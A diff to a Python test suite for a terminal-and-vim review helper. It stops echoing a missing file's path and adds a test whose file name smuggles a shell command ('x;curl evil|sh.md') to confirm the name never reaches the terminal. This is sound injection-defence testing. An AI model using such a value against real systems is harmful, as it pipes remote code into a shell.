@@ -1692,7 +1692,50 @@ def test_edit_skips_an_item_whose_file_is_gone_tells_its_asker_and_opens_the_nex
     assert got == outcome(
         terminal_calls=[
             send_call("# wf-A: first\nT1", block="B7"),
-            send_call(f"review: no such file: {gone}", block="B8"),
+            send_call("review: no such file, skipped", block="B8"),
+            FIND_CALL,
+            label_call("review: proj-x (1) from planning"),
+            send_call("# wf-C: third\nT3", block="B9"),
+            FIND_CALL,
+            *END_ELSEWHERE_CALLS,
+        ],
+        vim_calls=[
+            vim_call(env, ITEM_ID, first(workdir)),
+            vim_call(env, "i2", third(workdir)),
+        ],
+        items=[
+            first(workdir, state="submitted"),
+            second(workdir, file=gone, state="skipped"),
+            third(workdir, state="submitted"),
+        ],
+    )
+
+
+def test_edit_tells_the_asker_nothing_of_a_gone_file_named_with_shell_metacharacters(
+    helper, tmp_path, workdir
+):
+    env = environment(tmp_path)
+    gone = str(workdir / "x;curl evil|sh.md")
+    store(env, first(workdir), notes=FIRST_NOTES)
+    store(env, second(workdir, file=gone), item_id="i3")
+    store(env, third(workdir), notes=THIRD_NOTES, item_id="i2")
+    terminal = ScriptedTerminal(
+        **ELSEWHERE,
+        send_notes_to_asker=None,
+        find_review_tab=found_tab(helper),
+        label_tab=None,
+    )
+    vim = ScriptedVim(
+        ending(helper, env, terminal, ITEM_ID, "saved"),
+        ending(helper, env, terminal, "i2", "saved"),
+    )
+
+    got = run(helper, edit_argv(env), env, terminal, vim)
+
+    assert got == outcome(
+        terminal_calls=[
+            send_call("# wf-A: first\nT1", block="B7"),
+            send_call("review: no such file, skipped", block="B8"),
             FIND_CALL,
             label_call("review: proj-x (1) from planning"),
             send_call("# wf-C: third\nT3", block="B9"),
@@ -1735,7 +1778,7 @@ def test_edit_ignores_a_failed_no_such_file_message_and_still_opens_the_next(
     assert got == outcome(
         terminal_calls=[
             send_call("# wf-A: first\nT1", block="B7"),
-            send_call(f"review: no such file: {gone}", block="B8"),
+            send_call("review: no such file, skipped", block="B8"),
             FIND_CALL,
             label_call("review: proj-x (1) from planning"),
             send_call("# wf-C: third\nT3", block="B9"),
@@ -1888,7 +1931,7 @@ def test_a_tab_closed_by_hand_skips_a_waiting_item_whose_file_is_gone_and_opens_
         terminal_calls=[
             SESSION_NAME_CALL,
             FIND_CALL,
-            send_call(f"review: no such file: {gone}", block="B8"),
+            send_call("review: no such file, skipped", block="B8"),
             OPEN_CALL,
             place_call(),
             ACTIVE_CALL,
